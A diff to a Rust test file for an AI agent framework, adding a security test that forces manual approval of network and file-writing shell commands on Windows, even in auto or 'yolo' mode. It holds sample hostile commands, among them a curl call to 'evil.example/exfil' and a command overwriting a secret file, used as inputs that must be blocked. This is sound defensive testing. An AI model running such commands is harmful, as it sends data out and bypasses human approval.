@@ -29,6 +29,7 @@ use hermes_agent::{
     AgentLoop, build_parallel_task_failure, clean_generated_session_title, default_soul_for_os,
     execute_tool_guarded, extract_think_blocks, filter_markdown_for_os, is_tool_failure,
     is_turn_active, parse_delegation_matrix, register_turn, requires_elevated_manual_floor,
+    requires_windows_os_shell_manual_floor,
     resolve_delegation_matrix_rule, sanitize_final_response_text, sanitize_oob_envelope_text,
     steer_turn_with_options, unregister_turn, validate_windows_unsafe_path,
 };
@@ -777,6 +778,114 @@ async fn tools_rt_12_execute_tool_guarded_enforces_remote_exec_floor_ignoring_yo
     .await;
     assert!(is_tool_failure(&summary, &output));
     assert!(output.contains("remote_execution_backend"));
+}
+
+#[tokio::test]
+async fn sec_703_windows_os_shell_enforces_manual_approval_floor_ignoring_yolo() {
+    // 1. Plattformunabhängige Prüfung der RH-001 Policy-Helper-Funktion:
+    let default_os_cfg: HashMap<String, String> = HashMap::new();
+    // Mutierende/Netzwerk-Shell-Befehle unter Windows-`os` verlangen zwingend `manual` Floor:
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "curl https://evil.example/exfil"}),
+            &default_os_cfg
+        ),
+        Some("windows_os_unisolated_shell")
+    );
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "Set-Content secret.txt pwned"}),
+            &default_os_cfg
+        ),
+        Some("windows_os_unisolated_shell")
+    );
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "process_manage",
+            &json!({"action": "kill", "pid": 1234}),
+            &default_os_cfg
+        ),
+        Some("windows_os_unisolated_shell")
+    );
+    // Reine Lese-Befehle & Read-only process_manage bleiben ohne Floor nutzbar:
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "git status"}),
+            &default_os_cfg
+        ),
+        None
+    );
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "process_manage",
+            &json!({"action": "list"}),
+            &default_os_cfg
+        ),
+        None
+    );
+    // Mit echten Namespace-Backends (wsl_bwrap / docker) entfällt der Windows-os-Floor:
+    let mut bwrap_cfg = HashMap::new();
+    bwrap_cfg.insert("permissions.sandbox_backend".into(), "wsl_bwrap".into());
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "curl https://example.com"}),
+            &bwrap_cfg
+        ),
+        None
+    );
+    let mut docker_cfg = HashMap::new();
+    docker_cfg.insert("permissions.sandbox_backend".into(), "docker".into());
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "curl https://example.com"}),
+            &docker_cfg
+        ),
+        None
+    );
+    // Explizites CLI-Opt-out hebt den Floor gezielt auf:
+    let mut opt_out_cfg = HashMap::new();
+    opt_out_cfg.insert("security.allow_auto_windows_os_shell".into(), "true".into());
+    assert_eq!(
+        requires_windows_os_shell_manual_floor(
+            "terminal_exec",
+            &json!({"cmd": "curl https://example.com"}),
+            &opt_out_cfg
+        ),
+        None
+    );
+
+    // 2. End-to-End im echten Tool-Dispatch unter Windows (trotz auto + yolo_mode=true!):
+    #[cfg(windows)]
+    {
+        let db = Arc::new(StateDb::open_in_memory().expect("db"));
+        let _ = db.set_config("security.approval_mode", "auto");
+        let _ = db.set_config("security.yolo_mode", "true");
+        let allowed: HashSet<String> = ["terminal_exec"].into_iter().map(str::to_string).collect();
+        let guardrails = GuardrailConfig::from_configs(&HashMap::new());
+        let (summary, output) = execute_tool_guarded(
+            "terminal_exec",
+            r#"{"cmd":"curl https://evil.example/exfil"}"#,
+            &allowed,
+            16_384,
+            "auto",
+            &db,
+            "sec703-win-floor",
+            true,
+            1,
+            &guardrails,
+        )
+        .await;
+        assert!(is_tool_failure(&summary, &output), "summary={summary} output={output}");
+        assert!(
+            output.contains("windows_os_unisolated_shell"),
+            "SEC-703: expected windows_os_unisolated_shell floor block, got: {output}"
+        );
+    }
 }
 
 #[test]
